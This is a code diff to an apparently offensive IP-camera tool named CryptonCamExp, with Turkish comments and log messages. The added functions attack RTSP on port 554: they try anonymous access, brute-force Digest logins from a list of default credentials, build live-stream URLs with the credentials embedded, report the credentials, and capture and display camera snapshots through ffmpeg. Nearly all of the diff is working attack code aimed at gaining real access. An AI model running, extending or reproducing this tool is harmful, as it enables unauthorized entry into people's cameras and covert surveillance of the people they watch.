@@ -877,6 +877,10 @@ class CryptonCamExp:
     # ---------------- Cihaz Testleri -----------------
     def _test_device(self, ip, port, brand):
         """Bir cihaza karşı tüm testleri çalıştırır."""
+        if port == RTSP_PORT:
+            self._rtsp_only_test(ip, brand)
+            return
+
         https = (port == 443)
         creds = None
 
@@ -928,6 +932,50 @@ class CryptonCamExp:
             creds = self._brute_force(ip, port, https)
             if creds:
                 self._try_access(ip, port, creds=creds)
+
+    def _rtsp_only_test(self, ip, brand):
+        """Satır RTSP port'u (554) ise: anonim → Digest kaba kuvvet →
+        canlı akış URL'si + snapshot."""
+        self.log(f"ℹ {ip}:554 RTSP odaklı test başlıyor...")
+
+        # 1) Anonim erişim
+        r = try_rtsp_creds(ip)
+        if r:
+            self._rtsp_success(ip, brand, None, r)
+            return
+
+        # 2) RTSP Digest kaba kuvvet
+        self.log(f"🔑 {ip}:554 RTSP şifreli → Digest kaba kuvvet "
+                 f"({len(DEFAULT_CREDS)} deneme)...")
+        for user, pwd in DEFAULT_CREDS:
+            if not self.scanning:
+                return
+            r = try_rtsp_creds(ip, user, pwd)
+            if r:
+                self.log(f"✅ {ip}:554 RTSP GEÇERLİ → {user} / {pwd}")
+                self._rtsp_success(ip, brand, (user, pwd), r)
+                return
+
+        self.add_result(ip, RTSP_PORT, brand,
+                        "RTSP: varsayılan şifre tutmadı")
+        self.log(f"✖ {ip}:554 RTSP kimlik bilgileri bulunamadı.")
+
+    def _rtsp_success(self, ip, brand, creds, r):
+        path, _atype = r
+        if creds:
+            url = f"rtsp://{creds[0]}:{creds[1]}@{ip}:{RTSP_PORT}{path}"
+        else:
+            url = f"rtsp://{ip}:{RTSP_PORT}{path}"
+        self.rtsp_urls[ip] = url
+        self.log(f"🎬 {ip} → RTSP AKIŞ ERİŞİMİ! (URL: {url})")
+        self.add_result(ip, RTSP_PORT, brand, "🎬 Canlı akış erişimi!")
+        self._report_cred(ip, RTSP_PORT, f"RTSP CANLI AKIŞ: {url}")
+        snap = rtsp_snapshot_ffmpeg(ip, path, creds=creds)
+        if snap:
+            self.log(f"📸 {ip} kamera görüntüsü alındı (RTSP) → {snap}")
+            self.add_result(ip, RTSP_PORT, brand, "📸 Görüntü alındı!")
+            self._report_cred(ip, RTSP_PORT, f"SNAPSHOT (RTSP): {snap}")
+            self._show_snapshot(snap)
 
     def _brute_force(self, ip, port, https):
         """Bulgu: (user, pwd) tuple veya None döndürür."""
@@ -1033,12 +1081,22 @@ class CryptonCamExp:
 
     def _full_test(self, ip, port):
         """Tabloda çift tıklanınca tek cihaza odaklı tam test + erişim."""
-        saved = self.scanning
-        self.scanning = True
-        brand = detect_brand(ip, port, https=(port == 443))
-        self._test_device(ip, port, brand)
-        if not saved:
-            self.scanning = False
+        key = (ip, port)
+        if key in getattr(self, "_testing", set()):
+            self.log(f"ℹ {ip}:{port} için test zaten çalışıyor...")
+            return
+        if not hasattr(self, "_testing"):
+            self._testing = set()
+        self._testing.add(key)
+        try:
+            saved = self.scanning
+            self.scanning = True
+            brand = detect_brand(ip, port, https=(port == 443))
+            self._test_device(ip, port, brand)
+            if not saved:
+                self.scanning = False
+        finally:
+            self._testing.discard(key)
 
     def grab_selected(self):
         """Listeden seçili cihaza tam test + gerçek erişim uygular."""
